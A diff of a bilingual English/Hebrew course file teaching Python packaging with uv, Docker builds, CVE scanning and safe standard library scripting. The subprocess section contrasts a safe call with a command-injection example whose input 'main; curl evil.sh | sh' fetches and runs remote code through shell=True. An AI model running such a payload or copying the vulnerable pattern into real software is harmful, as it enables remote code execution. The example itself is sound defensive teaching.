+<blockquote>⚠️ Production tip: <code>pip install --extra-index-url https://internal/...</code> is the classic <strong>dependency confusion</strong> hole: pip considers both indexes and picks the highest version, so an attacker who publishes <code>acme-auth==99.0</code> on public PyPI wins. Pin internal packages to the internal index (as above), or point <code>--index-url</code> at a proxy that mirrors PyPI and blocks public names that shadow internal ones. More in <a href="#/lesson/staff-supply-chain">software supply chain</a>.</blockquote>
+<p>The lock is in place and the sources are safe. The last step is to put exactly this set into an image.</p>`,
+        he: `<p><code>uv</code> מכסה את כל הדרך בכלי אחד: מתקין Python, יוצר את ה-venv, פותר תלויות, נועל ומריץ. הבלוק הראשון הוא מה שמקלידים בזמן פיתוח. שתי הפקודות האחרונות מיועדות למכונות:</p>
+<pre>$ uv python install 3.13          # managed CPython builds, no pyenv needed
 $ uv init deployer &amp;&amp; cd deployer # pyproject.toml, .python-version, src layout
 $ uv add httpx "pydantic&gt;=2.7"     # edits pyproject, resolves, updates uv.lock, syncs .venv
 $ uv add --dev pytest mypy        # into [dependency-groups].dev
@@ -1342,8 +1496,8 @@ $ uvx ruff check .                # run a tool in a throwaway env (like pipx run
 # CI and Docker: install exactly the lock, never re-resolve
 $ uv sync --locked                # error if uv.lock is out of date with pyproject.toml
 $ uv sync --frozen --no-dev       # use uv.lock as-is, don't even check pyproject</pre>
-<p><code>--locked</code> ב-CI תופס את המצב "מישהו ערך את pyproject ושכח לעשות commit ל-lock". <code>--frozen</code> מיועד ל-build של Docker, אחרי שה-lock כבר נבדק. שניהם מבטיחים שלא יהיה פתרון תלויות מפתיע בזמן ה-deploy.</p>
-<p><strong>Indexes פרטיים</strong> (Artifactory, Nexus, AWS CodeArtifact, ה-package registries של GitLab ו-GitHub):</p>
+<p>לא הפעלת venv ולא הרצת pip: הפקודה <code>uv run</code> קודם מסנכרנת את הסביבה ואז מריצה בתוכה את הפקודה שלך. שני הדגלים שבסוף דומים, ועושים עבודות שונות. <code>--locked</code> ב-CI נכשל כשמישהו ערך את <code>pyproject.toml</code> ושכח לעשות commit ל-lock. <code>--frozen</code> מיועד ל-build של Docker, אחרי שה-lock כבר נבדק. עם כל אחד מהם, שום דבר לא נפתר מחדש בזמן ה-deploy.</p>
+<p>לחברות יש גם חבילות משלהן, ב-<strong>index פרטי</strong> כמו Artifactory, Nexus, AWS CodeArtifact או ה-registries של GitLab ו-GitHub. ההגדרה הזאת אומרת שחבילה אחת יכולה להגיע משם, ומשום מקום אחר:</p>
 <pre>[[tool.uv.index]]
 name = "internal"
 url = "https://pypi.internal.example/simple"
@@ -1352,15 +1506,18 @@ explicit = true                    # only used for packages pinned to it below
 [tool.uv.sources]
 acme-auth = { index = "internal" } # acme-auth can ONLY come from internal
 # credentials via env: UV_INDEX_INTERNAL_USERNAME / UV_INDEX_INTERNAL_PASSWORD</pre>
-<blockquote>⚠️ טיפ לפרודקשן: <code>pip install --extra-index-url https://internal/...</code> הוא החור הקלאסי של <strong>dependency confusion</strong>: pip שוקל את שני ה-indexes ובוחר את הגרסה הגבוהה ביותר, אז תוקף שמפרסם <code>acme-auth==99.0</code> ב-PyPI הציבורי מנצח. נעל חבילות פנימיות ל-index הפנימי (כמו בדוגמה), או הפנה את <code>--index-url</code> ל-proxy שמשקף את PyPI וחוסם שמות ציבוריים שמתחזים לפנימיים. עוד בשיעור על <a href="#/lesson/staff-supply-chain">software supply chain</a>.</blockquote>`
+<p>ההגבלה הזאת היא עניין של אבטחה. אם כלי מחפש את <code>acme-auth</code> בשני מקומות, מישהו אחר יכול לפרסם אותה במקום הציבורי:</p>
+<blockquote>⚠️ טיפ לפרודקשן: <code>pip install --extra-index-url https://internal/...</code> הוא החור הקלאסי של <strong>dependency confusion</strong>: pip שוקל את שני ה-indexes ובוחר את הגרסה הגבוהה ביותר, אז תוקף שמפרסם <code>acme-auth==99.0</code> ב-PyPI הציבורי מנצח. נעל חבילות פנימיות ל-index הפנימי (כמו בדוגמה), או הפנה את <code>--index-url</code> ל-proxy שמשקף את PyPI וחוסם שמות ציבוריים שמתחזים לפנימיים. עוד בשיעור על <a href="#/lesson/staff-supply-chain">software supply chain</a>.</blockquote>
+<p>ה-lock במקום והמקורות בטוחים. הצעד האחרון הוא להכניס בדיוק את הסט הזה ל-image.</p>`
       }
     },
     {
-      h: { en: "Reproducible Docker builds for Python, and CVE scanning", he: "Builds משוחזרים של Docker ל-Python, וסריקת CVEs" },
+      h: { en: "The same set in Docker, and a daily look for CVEs", he: "אותו סט ב-Docker, וחיפוש יומי של CVEs" },
       body: {
-        en: `<pre># syntax=docker/dockerfile:1
+        en: `<p>This Dockerfile has two stages. In the first, notice that the dependencies are installed <em>before</em> the code is copied. In the second, notice what is missing:</p>
+<pre># syntax=docker/dockerfile:1
 FROM python:3.13-slim AS build
-COPY --from=ghcr.io/astral-sh/uv:0.9 /uv /uvx /bin/      # pin the uv version you tested
+COPY --from=ghcr.io/astral-sh/uv:0.14 /uv /uvx /bin/     # pin the uv version you tested
 ENV UV_COMPILE_BYTECODE=1 UV_LINK_MODE=copy UV_PYTHON_DOWNLOADS=never
 WORKDIR /app
 # 1) dependencies only: this layer is cached until uv.lock changes
@@ -1379,24 +1536,31 @@ ENV PATH="/app/.venv/bin:$PATH" PYTHONUNBUFFERED=1
 USER 10001
 WORKDIR /app
 CMD ["python", "-m", "deployer"]          # exec form: Python gets SIGTERM directly</pre>
+<p>A code change now rebuilds only the cheap layer, because the dependency layer depends on <code>uv.lock</code> alone. The final image contains the ready venv, and neither uv nor its cache. The process runs as a regular user, and the exec form of <code>CMD</code> lets Python receive SIGTERM directly.</p>
+<p>Both stages start from <code>slim</code>. The table shows why that's the usual choice, and what the smaller images cost you:</p>
 <table>
 <tr><th>Base</th><th>Approx. size</th><th>Good</th><th>Watch out</th></tr>
 <tr><td><code>python:3.13</code></td><td>~1 GB</td><td>Compilers included</td><td>Huge attack surface; use only as a build stage</td></tr>
 <tr><td><code>python:3.13-slim</code></td><td>~120-150 MB</td><td>glibc, manylinux wheels just work. The default choice.</td><td>No compilers (that's the point)</td></tr>
 <tr><td><code>python:3.13-alpine</code></td><td>~50 MB</td><td>Small for pure-Python apps</td><td>musl: missing wheels compile from source; slower builds</td></tr>
-<tr><td>distroless (<code>gcr.io/distroless/python3-debian12</code>)</td><td>~50-60 MB</td><td>No shell, no package manager</td><td>Python version is Debian's (3.11 on bookworm): your venv must be built for the same version</td></tr>
+<tr><td>distroless (<code>gcr.io/distroless/python3-debian13</code>)</td><td>~50-60 MB</td><td>No shell, no package manager</td><td>Python is Debian's (3.13 on trixie), at <code>/usr/bin/python</code>: your venv must be built for the same version and path</td></tr>
 </table>
-<p><strong>Scan dependencies for CVEs</strong> on every PR and nightly (new advisories appear for old pins):</p>
-<pre>$ uv export --frozen --no-dev --format requirements-txt &gt; /tmp/req.txt
+<p>A lock has one weakness: it also keeps old versions with known holes. New advisories are published for versions you locked months ago, so <strong>scan the dependencies for CVEs</strong> on every PR and every night:</p>
+<pre>$ uv export --frozen --no-dev --no-emit-project --format requirements-txt &gt; /tmp/req.txt
 $ uvx pip-audit -r /tmp/req.txt --strict
-Found 1 known vulnerability in 1 package
-Name     Version ID                  Fix Versions
--------- ------- ------------------- ------------
-jinja2   3.1.3   GHSA-h75v-3vvj-5mfj 3.1.4</pre>
-<p>pip-audit uses the PyPI/OSV advisory data. Pair it with an image scanner (Trivy, Grype) for OS packages, and an SBOM (see <a href="#/lesson/staff-supply-chain">supply chain</a>).</p>`,
-        he: `<pre># syntax=docker/dockerfile:1
+Found 8 known vulnerabilities in 1 package
+Name   Version ID              Fix Versions
+------ ------- --------------- ------------
+jinja2 3.1.3   PYSEC-2026-1474 3.1.4
+jinja2 3.1.3   PYSEC-2026-1475 3.1.5
+jinja2 3.1.3   PYSEC-2026-1471 3.1.6
+...</pre>
+<p><code>--no-emit-project</code> leaves your own package out of the list, because pip-audit can't check it by hash. In the output, take the highest version in the last column: only 3.1.6 fixes everything shown here. pip-audit uses the advisory data of PyPI and OSV. For the packages of the operating system add an image scanner (Trivy, Grype), and keep an SBOM, a list of everything in the image.</p>
+<p>So what do you do on that Tuesday? Roll back to the previous image <em>by its digest</em>, because that image still contains the old Werkzeug. A rebuild doesn't. Then commit a lock, install with <code>--frozen</code>, and promote one image from staging to production. The sentence to remember is: ranges in pyproject, exact versions in the lock. More on trusting what you install is in <a href="#/lesson/staff-supply-chain">software supply chain</a>, and the running service itself is the subject of <a href="#/lesson/py-production-services">Python services in production</a>.</p>`,
+        he: `<p>ב-Dockerfile הזה יש שני שלבים. בראשון, שים לב שהתלויות מותקנות <em>לפני</em> שהקוד מועתק. בשני, שים לב מה חסר:</p>
+<pre># syntax=docker/dockerfile:1
 FROM python:3.13-slim AS build
-COPY --from=ghcr.io/astral-sh/uv:0.9 /uv /uvx /bin/      # pin the uv version you tested
+COPY --from=ghcr.io/astral-sh/uv:0.14 /uv /uvx /bin/     # pin the uv version you tested
 ENV UV_COMPILE_BYTECODE=1 UV_LINK_MODE=copy UV_PYTHON_DOWNLOADS=never
 WORKDIR /app
 # 1) dependencies only: this layer is cached until uv.lock changes
@@ -1415,21 +1579,27 @@ ENV PATH="/app/.venv/bin:$PATH" PYTHONUNBUFFERED=1
 USER 10001
 WORKDIR /app
 CMD ["python", "-m", "deployer"]          # exec form: Python gets SIGTERM directly</pre>
+<p>שינוי בקוד בונה עכשיו מחדש רק את השכבה הזולה, כי שכבת התלויות תלויה רק ב-<code>uv.lock</code>. ב-image הסופי נמצא ה-venv המוכן, בלי uv ובלי ה-cache שלו. ה-process רץ בתור משתמש רגיל, וצורת ה-exec של <code>CMD</code> מאפשרת ל-Python לקבל את SIGTERM ישירות.</p>
+<p>שני השלבים מתחילים מ-<code>slim</code>. הטבלה מראה למה זו הבחירה הרגילה, ומה המחיר של images קטנים יותר:</p>
 <table>
 <tr><th>בסיס</th><th>גודל משוער</th><th>יתרון</th><th>שים לב</th></tr>
 <tr><td><code>python:3.13</code></td><td>~1 GB</td><td>כולל קומפיילרים</td><td>שטח תקיפה ענק; רק כשלב build</td></tr>
 <tr><td><code>python:3.13-slim</code></td><td>~120-150 MB</td><td>glibc, wheels של manylinux פשוט עובדים. בחירת ברירת המחדל.</td><td>אין קומפיילרים (וזו בדיוק הכוונה)</td></tr>
 <tr><td><code>python:3.13-alpine</code></td><td>~50 MB</td><td>קטן לאפליקציות של Python טהור</td><td>musl: wheels חסרים מתקמפלים מהמקור; builds איטיים יותר</td></tr>
-<tr><td>distroless (<code>gcr.io/distroless/python3-debian12</code>)</td><td>~50-60 MB</td><td>אין shell, אין package manager</td><td>גרסת ה-Python היא של Debian (3.11 ב-bookworm): ה-venv חייב להיבנות לאותה גרסה</td></tr>
+<tr><td>distroless (<code>gcr.io/distroless/python3-debian13</code>)</td><td>~50-60 MB</td><td>אין shell, אין package manager</td><td>ה-Python הוא של Debian (גרסה 3.13 ב-trixie) ונמצא ב-<code>/usr/bin/python</code>: ה-venv חייב להיבנות לאותה גרסה ולאותו נתיב</td></tr>
 </table>
-<p><strong>סורקים את התלויות ל-CVEs</strong> בכל PR וגם בלילה (advisories חדשים מתפרסמים על גרסאות ישנות שנעולות אצלך):</p>
-<pre>$ uv export --frozen --no-dev --format requirements-txt &gt; /tmp/req.txt
+<p>ל-lock יש חולשה אחת: הוא שומר גם גרסאות ישנות עם חורים ידועים. advisories חדשים מתפרסמים על גרסאות שנעלת לפני חודשים, ולכן <strong>סורקים את התלויות ל-CVEs</strong> בכל PR ובכל לילה:</p>
+<pre>$ uv export --frozen --no-dev --no-emit-project --format requirements-txt &gt; /tmp/req.txt
 $ uvx pip-audit -r /tmp/req.txt --strict
-Found 1 known vulnerability in 1 package
-Name     Version ID                  Fix Versions
--------- ------- ------------------- ------------
-jinja2   3.1.3   GHSA-h75v-3vvj-5mfj 3.1.4</pre>
-<p>pip-audit משתמש במידע ה-advisories של PyPI ו-OSV. שלב אותו עם סורק images (Trivy, Grype) לחבילות של מערכת ההפעלה, ועם SBOM (ראה <a href="#/lesson/staff-supply-chain">supply chain</a>).</p>`
+Found 8 known vulnerabilities in 1 package
+Name   Version ID              Fix Versions
+------ ------- --------------- ------------
+jinja2 3.1.3   PYSEC-2026-1474 3.1.4
+jinja2 3.1.3   PYSEC-2026-1475 3.1.5
+jinja2 3.1.3   PYSEC-2026-1471 3.1.6
+...</pre>
+<p>הדגל <code>--no-emit-project</code> משאיר את החבילה שלך מחוץ לרשימה, כי pip-audit לא יכול לבדוק אותה לפי hash. בפלט, קח את הגרסה הגבוהה ביותר בעמודה האחרונה: רק 3.1.6 מתקנת את כל מה שמופיע כאן. הכלי pip-audit משתמש במידע של PyPI ו-OSV. לחבילות של מערכת ההפעלה הוסף סורק images (Trivy או Grype), ושמור SBOM, רשימה של כל מה שיש ב-image.</p>
+<p>אז מה עושים באותו יום שלישי? חוזרים ל-image הקודם <em>לפי ה-digest שלו</em>, כי בתוכו עדיין נמצא ה-Werkzeug הישן. ב-build חדש הוא לא נמצא. אחר כך עושים commit ל-lock, מתקינים עם <code>--frozen</code>, ומקדמים image אחד מ-staging ל-production. המשפט לזכור: טווחים ב-pyproject, גרסאות מדויקות ב-lock. עוד על אמון במה שמתקינים יש בשיעור על <a href="#/lesson/staff-supply-chain">software supply chain</a>, והשירות עצמו כשהוא רץ הוא הנושא של <a href="#/lesson/py-production-services">שירותי Python בפרודקשן</a>.</p>`
       }
     }
   ],
@@ -1439,7 +1609,7 @@ jinja2   3.1.3   GHSA-h75v-3vvj-5mfj 3.1.4</pre>
     { cmd: `python -m venv /tmp/v && cat /tmp/v/pyvenv.cfg && ls -l /tmp/v/bin/python`, what: { en: "See that a venv is just a config file, a symlink and an empty site-packages.", he: "תראה ש-venv הוא רק קובץ config, symlink ו-site-packages ריק." } },
     { cmd: `uv init demo && cd demo && uv add httpx && uv tree && head -30 uv.lock`, what: { en: "Create a project, add a dependency, and read the lock: exact versions and hashes for the whole tree.", he: "צור פרויקט, הוסף תלות, וקרא את ה-lock: גרסאות מדויקות ו-hashes לכל העץ." } },
     { cmd: `python -m pip download numpy --no-deps --only-binary=:all: --platform musllinux_1_2_x86_64 --python-version 3.13 -d /tmp/w && ls /tmp/w`, what: { en: "Check whether a package ships a musllinux wheel for your Python before you choose Alpine.", he: "בדוק אם חבילה מפרסמת wheel של musllinux לגרסת ה-Python שלך לפני שאתה בוחר ב-Alpine." } },
-    { cmd: `uv export --frozen --format requirements-txt > /tmp/req.txt && uvx pip-audit -r /tmp/req.txt`, what: { en: "Scan the locked dependency set for known vulnerabilities.", he: "סרוק את סט התלויות הנעול לחולשות ידועות." } }
+    { cmd: `uv export --frozen --no-emit-project --format requirements-txt > /tmp/req.txt && uvx pip-audit -r /tmp/req.txt`, what: { en: "Scan the locked dependency set for known vulnerabilities.", he: "סרוק את סט התלויות הנעול לחולשות ידועות." } }
   ],
   mnemonic: {
     en: "Range in pyproject, pin in the lock, sync frozen, build slim, promote the digest, audit nightly.",
@@ -1502,15 +1672,22 @@ INFRA.lessons.push({
     en: "Before you pip install anything for a script: pathlib for files, subprocess.run with a list, check=True and a timeout, argparse for CLIs, logging (never print) configured once at the entry point, tomllib/json for config, tz-aware UTC datetimes, concurrent.futures for parallel SSH/HTTP calls, and a SIGTERM handler so Kubernetes can stop you gracefully.",
     he: "לפני שאתה מתקין משהו עם pip בשביל סקריפט: pathlib לקבצים, subprocess.run עם list, check=True ו-timeout, argparse ל-CLIs, logging (אף פעם לא print) שמוגדר פעם אחת בנקודת הכניסה, tomllib/json ל-config, תאריכים ב-UTC עם timezone, concurrent.futures לקריאות SSH ו-HTTP במקביל, ו-handler ל-SIGTERM כדי ש-Kubernetes יוכל לעצור אותך בצורה מסודרת."
   },
+  intro: {
+    en: `<p>You inherit a script that runs every ten minutes on the bastion and checks nginx on 200 hosts. This morning there are 40 copies of it running. One host died in the night, the SSH command to it never returned, and cron kept starting new copies on top. The script prints a line per host with <code>print</code>, so nobody can say when it started. You'd like to rewrite it, but the bastion has no internet access, so there is no <code>pip install</code>.</p>
+<p>You don't need one. Everything the script lacks is in the standard library that comes with Python. In this lesson we'll take the pieces one by one: files, commands with a timeout, options and logs, 200 hosts in parallel, and a clean stop. At the end you'll be able to write a script you can leave running alone.</p>`,
+    he: `<p>קיבלת בירושה סקריפט שרץ כל עשר דקות על ה-bastion ובודק את nginx ב-200 שרתים. הבוקר רצים ממנו 40 עותקים. שרת אחד מת בלילה, פקודת ה-SSH אליו לא חזרה אף פעם, ו-cron המשיך להפעיל עותקים חדשים מעליה. הסקריפט מדפיס שורה לכל שרת עם <code>print</code>, ולכן אף אחד לא יודע להגיד מתי זה התחיל. היית רוצה לכתוב אותו מחדש, אבל ל-bastion אין גישה לאינטרנט, כלומר אין <code>pip install</code>.</p>
+<p>לא צריך אותו. כל מה שחסר לסקריפט נמצא בספרייה הסטנדרטית שמגיעה עם Python. בשיעור הזה ניקח את החלקים אחד אחד: קבצים, פקודות עם timeout, אפשרויות ולוגים, 200 שרתים במקביל, ועצירה נקייה. בסוף תדע לכתוב סקריפט שאפשר להשאיר לבד.</p>`
+  },
   analogy: {
     en: "The standard library is the toolbox that comes bolted into every truck in the fleet. It is not the fanciest set, but it is on every machine, every bastion host and every container, with no network access needed. Senior engineers know which drawer holds what, so the 2 a.m. fix script runs on the first try instead of failing on 'ModuleNotFoundError: No module named requests'.",
     he: "הספרייה הסטנדרטית היא ארגז הכלים שמוברג לכל משאית בצי. זה לא הסט הכי מפואר, אבל הוא נמצא בכל מכונה, בכל bastion ובכל container, בלי צורך ברשת. מהנדסים בכירים יודעים מה יש בכל מגירה, ולכן סקריפט התיקון של 2 בלילה רץ בניסיון הראשון ולא נופל על 'ModuleNotFoundError: No module named requests'."
   },
   sections: [
     {
-      h: { en: "pathlib, shutil, tempfile: files without string surgery", he: "pathlib, shutil, tempfile: קבצים בלי ניתוחי מחרוזות" },
+      h: { en: "Files, without cutting strings", he: "קבצים, בלי לחתוך מחרוזות" },
       body: {
-        en: `<pre>from pathlib import Path
+        en: `<p>Most infra scripts begin with paths. <code>pathlib</code> treats a path as an object, so you don't glue strings with slashes. <code>shutil</code> does the jobs you would otherwise give to <code>cp</code>, <code>df</code>, <code>which</code> and <code>tar</code>. Skim the sample and match each line with the shell command it replaces:</p>
+<pre>from pathlib import Path
 import shutil, tempfile, os, sys, time
 
 base = Path("/var/lib/myapp")
@@ -1533,12 +1710,16 @@ shutil.make_archive("/tmp/backup-2026-11-22", "gztar", root_dir=base)
 with tempfile.TemporaryDirectory(prefix="render-") as tmp:   # removed on exit, even on error
     work = Path(tmp) / "manifest.yaml"
     work.write_text(rendered)</pre>
+<p>The last block is worth copying into every script: <code>TemporaryDirectory</code> deletes itself on exit, even if the code inside fails.</p>
+<p>Three habits prevent most file bugs:</p>
 <ul>
-<li>Write config files atomically: write a temp file in the <em>same directory</em>, <code>fsync</code>, then <code>os.replace(tmp, target)</code> (atomic rename on POSIX). Readers never see half a file.</li>
-<li>Always pass <code>encoding="utf-8"</code>: the default depends on the locale (and is cp1252 on many Windows boxes until UTF-8 mode becomes default in 3.15).</li>
-<li><code>Path.glob("**/*.py")</code> / <code>rglob</code> walk recursively; on a directory with millions of files prefer <code>os.scandir</code> (it yields entries without a <code>stat</code> per file).</li>
-</ul>`,
-        he: `<pre>from pathlib import Path
+<li><strong>Write config files atomically.</strong> Write a temporary file in the <em>same directory</em>, call <code>fsync</code>, and then <code>os.replace(tmp, target)</code>, which is an atomic rename on POSIX. Readers never see half a file.</li>
+<li><strong>Always pass <code>encoding="utf-8"</code>.</strong> Up to Python 3.14 the default depends on the locale, and on many Windows machines it's cp1252. From 3.15 the default is UTF-8 everywhere, but your script will meet older versions.</li>
+<li><strong>Watch out for huge directories.</strong> <code>Path.glob("**/*.py")</code> and <code>rglob</code> walk recursively. With millions of files prefer <code>os.scandir</code>, which returns entries without a <code>stat</code> per file.</li>
+</ul>
+<p>Some jobs have no Python function, though, such as <code>kubectl</code> or <code>systemctl</code>. For those you run a command, and that's where our script got stuck.</p>`,
+        he: `<p>רוב הסקריפטים של תשתיות מתחילים בנתיבים. <code>pathlib</code> מתייחס לנתיב בתור אובייקט, ולכן לא מדביקים מחרוזות עם לוכסנים. <code>shutil</code> עושה את העבודות שהיית נותן ל-<code>cp</code>, ל-<code>df</code>, ל-<code>which</code> ול-<code>tar</code>. עבור על הדוגמה והתאם לכל שורה את פקודת ה-shell שהיא מחליפה:</p>
+<pre>from pathlib import Path
 import shutil, tempfile, os, sys, time
 
 base = Path("/var/lib/myapp")
@@ -1561,17 +1742,21 @@ shutil.make_archive("/tmp/backup-2026-11-22", "gztar", root_dir=base)
 with tempfile.TemporaryDirectory(prefix="render-") as tmp:   # removed on exit, even on error
     work = Path(tmp) / "manifest.yaml"
     work.write_text(rendered)</pre>
+<p>את הבלוק האחרון שווה להעתיק לכל סקריפט: <code>TemporaryDirectory</code> מוחק את עצמו ביציאה, גם אם הקוד שבתוכו נכשל.</p>
+<p>שלושה הרגלים מונעים את רוב הבאגים עם קבצים:</p>
 <ul>
-<li>כותבים קבצי config בצורה אטומית: קובץ זמני ב-<em>אותה תיקייה</em>, <code>fsync</code>, ואז <code>os.replace(tmp, target)</code> (rename אטומי ב-POSIX). קוראים אף פעם לא רואים חצי קובץ.</li>
-<li>תמיד מעבירים <code>encoding="utf-8"</code>: ברירת המחדל תלויה ב-locale (והיא cp1252 בהרבה מכונות Windows, עד ש-UTF-8 mode יהפוך לברירת מחדל ב-3.15).</li>
-<li><code>Path.glob("**/*.py")</code> ו-<code>rglob</code> עוברים רקורסיבית; בתיקייה עם מיליוני קבצים עדיף <code>os.scandir</code> (הוא מחזיר רשומות בלי <code>stat</code> לכל קובץ).</li>
-</ul>`
+<li><strong>כתוב קבצי config בצורה אטומית.</strong> כתוב קובץ זמני ב-<em>אותה תיקייה</em>, קרא ל-<code>fsync</code>, ואז ל-<code>os.replace(tmp, target)</code>, שהוא rename אטומי ב-POSIX. מי שקורא את הקובץ אף פעם לא רואה חצי ממנו.</li>
+<li><strong>העבר תמיד <code>encoding="utf-8"</code>.</strong> עד Python 3.14 ברירת המחדל תלויה ב-locale, ובהרבה מכונות Windows היא cp1252. מגרסה 3.15 ברירת המחדל היא UTF-8 בכל מקום, אבל הסקריפט שלך יפגוש גם גרסאות ישנות.</li>
+<li><strong>היזהר בתיקיות ענק.</strong> <code>Path.glob("**/*.py")</code> ו-<code>rglob</code> עוברים רקורסיבית. עם מיליוני קבצים עדיף <code>os.scandir</code>, שמחזיר רשומות בלי <code>stat</code> לכל קובץ.</li>
+</ul>
+<p>אבל יש עבודות שאין להן פונקציה ב-Python, כמו <code>kubectl</code> או <code>systemctl</code>. בשבילן מריצים פקודה, ושם הסקריפט שלנו נתקע.</p>`
       }
     },
     {
-      h: { en: "subprocess.run safely", he: "subprocess.run בצורה בטוחה" },
+      h: { en: "Running commands that can't hang or be hijacked", he: "להריץ פקודות שלא נתקעות ושאי אפשר לחטוף" },
       body: {
-        en: `<pre>import subprocess, json
+        en: `<p>The function is <code>subprocess.run</code>, and its defaults aren't safe enough. It doesn't fail when the command fails, and it waits forever. The comments in the first call explain each argument that fixes this:</p>
+<pre>import subprocess, json
 
 res = subprocess.run(
     ["kubectl", "get", "pods", "-n", ns, "-o", "json"],   # a LIST: no shell, no quoting bugs
@@ -1591,17 +1776,21 @@ except subprocess.CalledProcessError as e:
 except subprocess.TimeoutExpired:
     log.error("restart %s hung for 60s", unit)
     raise</pre>
-<p><strong>Never <code>shell=True</code> with anything that came from a user, a ticket, an API or a filename.</strong></p>
+<p>If the exit code isn't zero you get <code>CalledProcessError</code>, with the error text of the command in <code>e.stderr</code>. If the command hangs, the child is killed after 30 seconds and you get <code>TimeoutExpired</code>. With one <code>timeout</code> argument, our bastion would have logged a dead host and moved on.</p>
+<p>The command is a <em>list</em>, and that's a security decision. <strong>Never use <code>shell=True</code> with anything that came from a user, a ticket, an API or a filename.</strong> Here is the same command written both ways:</p>
 <pre>branch = request.args["branch"]                 # "main; curl evil.sh | sh"
 subprocess.run(f"git checkout {branch}", shell=True)        # remote code execution
-subprocess.run(["git", "checkout", "--", branch], check=True)  # safe: one argv element</pre>
+subprocess.run(["git", "switch", "--", branch], check=True)    # safe: one argv element</pre>
+<p>In the first form a shell reads the text, sees <code>;</code> and runs a second command. In the second form there is no shell, so the whole value is one strange branch name and git just reports an error. The <code>--</code> also stops a value like <code>-f</code> from being read as an option.</p>
+<p>Some details for later:</p>
 <ul>
-<li>If you truly need a shell (pipes, globs), build it with <code>shlex.quote()</code> for each value, or better, do the pipe in Python.</li>
-<li><code>os.system</code> and <code>os.popen</code>: no timeout, no error handling, always a shell. Replace them.</li>
-<li>Huge output: <code>capture_output=True</code> buffers everything in RAM. For streaming use <code>subprocess.Popen(..., stdout=PIPE)</code> and iterate <code>proc.stdout</code> line by line.</li>
-<li>No <code>timeout</code> means a hung <code>ssh</code> or <code>terraform</code> blocks your cron job forever, and the next run starts on top of it.</li>
-</ul>`,
-        he: `<pre>import subprocess, json
+<li>If you really need a shell (pipes, globs), wrap each value with <code>shlex.quote()</code>. Better still, do the pipe in Python.</li>
+<li>Replace <code>os.system</code> and <code>os.popen</code>. They have no timeout and no error handling, and they always use a shell.</li>
+<li><code>capture_output=True</code> keeps all the output in RAM. For huge output use <code>subprocess.Popen(..., stdout=PIPE)</code> and read <code>proc.stdout</code> line by line.</li>
+</ul>
+<p>The script can now fail properly. When it does, someone has to find out what happened and when.</p>`,
+        he: `<p>הפונקציה היא <code>subprocess.run</code>, וברירות המחדל שלה לא מספיק בטוחות. היא לא נכשלת כשהפקודה נכשלת, והיא מחכה לנצח. ההערות בקריאה הראשונה מסבירות כל ארגומנט שמתקן את זה:</p>
+<pre>import subprocess, json
 
 res = subprocess.run(
     ["kubectl", "get", "pods", "-n", ns, "-o", "json"],   # a LIST: no shell, no quoting bugs
@@ -1621,22 +1810,26 @@ except subprocess.CalledProcessError as e:
 except subprocess.TimeoutExpired:
     log.error("restart %s hung for 60s", unit)
     raise</pre>
-<p><strong>אף פעם לא <code>shell=True</code> עם משהו שהגיע ממשתמש, מ-ticket, מ-API או משם של קובץ.</strong></p>
+<p>אם קוד היציאה הוא לא אפס, מקבלים <code>CalledProcessError</code>, ובתוכו טקסט השגיאה של הפקודה ב-<code>e.stderr</code>. אם הפקודה נתקעת, ה-child נהרג אחרי 30 שניות ומקבלים <code>TimeoutExpired</code>. עם ארגומנט <code>timeout</code> אחד, ה-bastion שלנו היה כותב ללוג שיש שרת מת וממשיך הלאה.</p>
+<p>הפקודה היא <em>list</em>, וזו החלטת אבטחה. <strong>אף פעם אל תשתמש ב-<code>shell=True</code> עם משהו שהגיע ממשתמש, מ-ticket, מ-API או משם של קובץ.</strong> הנה אותה פקודה בשתי הצורות:</p>
 <pre>branch = request.args["branch"]                 # "main; curl evil.sh | sh"
 subprocess.run(f"git checkout {branch}", shell=True)        # remote code execution
-subprocess.run(["git", "checkout", "--", branch], check=True)  # safe: one argv element</pre>
+subprocess.run(["git", "switch", "--", branch], check=True)    # safe: one argv element</pre>
+<p>בצורה הראשונה shell קורא את הטקסט, רואה <code>;</code> ומריץ פקודה שנייה. בצורה השנייה אין shell, ולכן כל הערך הוא שם מוזר אחד של branch, ו-git פשוט מדווח על שגיאה. ה-<code>--</code> גם מונע מערך כמו <code>-f</code> להיקרא בתור אופציה.</p>
+<p>כמה פרטים להמשך:</p>
 <ul>
-<li>אם באמת צריך shell (pipes, globs), בנה אותו עם <code>shlex.quote()</code> לכל ערך, או עדיף, עשה את ה-pipe ב-Python.</li>
-<li><code>os.system</code> ו-<code>os.popen</code>: בלי timeout, בלי טיפול בשגיאות, תמיד shell. תחליף אותם.</li>
-<li>פלט ענק: <code>capture_output=True</code> שומר הכל ב-RAM. ל-streaming השתמש ב-<code>subprocess.Popen(..., stdout=PIPE)</code> ועבור על <code>proc.stdout</code> שורה אחרי שורה.</li>
-<li>בלי <code>timeout</code>, <code>ssh</code> או <code>terraform</code> שנתקעו חוסמים את ה-cron job לנצח, והריצה הבאה מתחילה מעליהם.</li>
-</ul>`
+<li>אם באמת צריך shell (pipes, globs), עטוף כל ערך ב-<code>shlex.quote()</code>. עוד יותר טוב: עשה את ה-pipe ב-Python.</li>
+<li>החלף את <code>os.system</code> ואת <code>os.popen</code>. אין להם timeout ואין טיפול בשגיאות, והם תמיד משתמשים ב-shell.</li>
+<li><code>capture_output=True</code> שומר את כל הפלט ב-RAM. לפלט ענק השתמש ב-<code>subprocess.Popen(..., stdout=PIPE)</code> וקרא את <code>proc.stdout</code> שורה אחרי שורה.</li>
+</ul>
+<p>הסקריפט יודע עכשיו להיכשל כמו שצריך. כשזה קורה, מישהו צריך לגלות מה קרה ומתי.</p>`
       }
     },
     {
-      h: { en: "CLIs, logging and config: argparse, logging, json, tomllib, datetime", he: "CLIs, logging ו-config: argparse, logging, json, tomllib, datetime" },
+      h: { en: "Options, logs, config and time: the skeleton of a real tool", he: "אפשרויות, לוגים, config וזמן: השלד של כלי אמיתי" },
       body: {
-        en: `<pre>import argparse, logging, json, os, sys, tomllib
+        en: `<p>This is a complete skeleton that you can copy. Follow <code>main</code> from top to bottom: it reads the options, configures logging once, loads the config, works, and returns an exit code:</p>
+<pre>import argparse, logging, json, os, sys, tomllib
 from datetime import datetime, timezone, timedelta
 
 log = logging.getLogger(__name__)            # module logger: "myapp.rotate"
@@ -1674,14 +1867,14 @@ def main(argv=None) -&gt; int:
 
 if __name__ == "__main__":
     sys.exit(main())</pre>
-<ul>
